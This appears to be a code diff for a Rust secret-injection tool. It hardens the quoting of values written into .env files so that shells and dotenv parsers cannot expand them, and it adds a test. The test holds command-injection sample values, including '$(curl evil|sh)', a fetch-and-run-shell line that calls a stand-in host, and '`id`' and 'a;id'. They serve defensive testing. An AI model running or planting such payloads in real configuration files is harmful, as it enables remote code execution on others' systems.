@@ -627,20 +627,60 @@ fn yaml_needs_quoting(val: &str) -> bool {
         || has_line_break_or_control(val)
 }
 
+/// Whether `val` holds characters that a shell or an interpolating dotenv
+/// parser expands inside double quotes.
+fn env_has_expansion(val: &str) -> bool {
+    val.contains(['$', '`'])
+}
+
+/// Whether `val` cannot stand as a bare word in a .env file that a shell
+/// sources: whitespace, comments, quotes, escapes, expansions and shell
+/// operators all need quoting.
 fn env_needs_quoting(val: &str) -> bool {
-    if val.trim() != val {
-        return true;
+    val.chars().any(|c| {
+        c.is_whitespace()
+            || matches!(
+                c,
+                '#' | '"'
+                    | '\''
+                    | '\\'
+                    | '$'
+                    | '`'
+                    | ';'
+                    | '&'
+                    | '|'
+                    | '<'
+                    | '>'
+                    | '('
+                    | ')'
+                    | '~'
+                    | '!'
+                    | '*'
+                    | '?'
+                    | '['
+                    | ']'
+                    | '{'
+                    | '}'
+            )
+    }) || has_line_break_or_control(val)
+}
+
+/// Quotes a standalone .env value. Values with `$` or a backtick go in single
+/// quotes, the only form in which shells and dotenv parsers expand nothing.
+fn quote_env_value(val: &str) -> Result<Zeroizing<String>> {
+    if !env_has_expansion(val) {
+        return Ok(quote_double_escaped(val));
     }
-    val.contains('\n')
-        || val.contains('\r')
-        || val.contains('\t')
-        || val.contains(" #")
-        || val.contains('#')
-        || val.contains('"')
-        || val.contains('\'')
-        || val.contains('\\')
-        || val.contains(' ')
-        || val.chars().any(char::is_control)
+    if val.contains('\'') || has_line_break_or_control(val) {
+        bail!(
+            "cannot inject secret containing `$` or a backtick together with `'` or a line break into a .env file"
+        );
+    }
+    let mut quoted = Zeroizing::new(String::with_capacity(val.len() + 2));
+    quoted.push('\'');
+    quoted.push_str(val);
+    quoted.push('\'');
+    Ok(quoted)
 }
 
 fn format_injected_value(
@@ -666,7 +706,14 @@ fn format_injected_value(
         },
         InjectFormat::Toml => format_toml_value(template, ph_start, val),
         InjectFormat::Env => match line_quote_state(line_prefix) {
-            QuoteState::Double => Ok(escape_basic_inner(val, true)),
+            QuoteState::Double => {
+                if env_has_expansion(val) {
+                    bail!(
+                        "cannot inject secret containing `$` or a backtick into double-quoted .env value; make the placeholder the whole value or use single quotes"
+                    );
+                }
+                Ok(escape_basic_inner(val, true))
+            }
             QuoteState::Single => {
                 if val.contains('\'') {
                     bail!(
@@ -688,13 +735,13 @@ fn format_injected_value(
                     && (line_suffix.trim().is_empty() || line_suffix.trim_start().starts_with('#'));
                 if standalone_rhs {
                     if env_needs_quoting(val) {
-                        Ok(quote_double_escaped(val))
+                        quote_env_value(val)
                     } else {
                         Ok(Zeroizing::new(val.to_owned()))
                     }
-                } else if has_line_break_or_control(val) {
+                } else if env_needs_quoting(val) {
                     bail!(
-                        "cannot inject multiline/control secret into unquoted .env text; make the placeholder the whole value or put it in double quotes"
+                        "cannot inject secret with line breaks, spaces or shell syntax characters into unquoted .env text; make the placeholder the whole value or quote it"
                     );
                 } else {
                     Ok(Zeroizing::new(val.to_owned()))
@@ -1894,5 +1941,48 @@ mod tests {
         assert!(inject_one("password: '{{ x }}'", separated, InjectFormat::Yaml).is_err());
         let double = inject_one("password: \"{{ x }}\"", separated, InjectFormat::Yaml).unwrap();
         assert!(!double.contains(['\u{2028}', '\u{2029}', '\u{85}']));
+    }
+
+    #[test]
+    fn inject_keeps_shell_expansion_out_of_env_values() {
+        // Standalone values with `$` or a backtick are single-quoted, and the
+        // result parses back to the same value.
+        for value in ["$(curl evil|sh)", "${HOME}", "`id`", "pa$$word"] {
+            let line = format!(
+                "PASS={}",
+                inject_one("PASS={{ x }}", value, InjectFormat::Env)
+                    .unwrap()
+                    .as_str()
+            );
+            assert_eq!(line, format!("PASS='{value}'"));
+            let parsed = parse_env_file_lines(&line).unwrap();
+            assert_eq!(parsed[0].1.as_str(), value);
+        }
+
+        // Shell operators in a standalone value are quoted rather than bare.
+        assert_eq!(
+            inject_one("PASS={{ x }}", "a;id", InjectFormat::Env).unwrap(),
+            "\"a;id\""
+        );
+
+        // A value that single quotes cannot hold is refused.
+        assert!(inject_one("PASS={{ x }}", "$x'y", InjectFormat::Env).is_err());
+        assert!(inject_one("PASS={{ x }}", "$x\ny", InjectFormat::Env).is_err());
+
+        // Double quotes do not stop expansion, so the value is refused there.
+        assert!(inject_one("PASS=\"{{ x }}\"", "$(id)", InjectFormat::Env).is_err());
+        assert!(inject_one("PASS=\"{{ x }}\"", "`id`", InjectFormat::Env).is_err());
+        assert_eq!(
+            inject_one("PASS='{{ x }}'", "$(id)", InjectFormat::Env).unwrap(),
+            "$(id)"
+        );
+
+        // Embedded in other text, nothing that needs quoting is accepted.
+        for value in ["$(id)", "`id`", "a;id", "a b", "a#b"] {
+            assert!(
+                inject_one("URL=postgres://u:{{ x }}@db", value, InjectFormat::Env).is_err(),
+                "{value:?}"
+            );
+        }
     }
 }
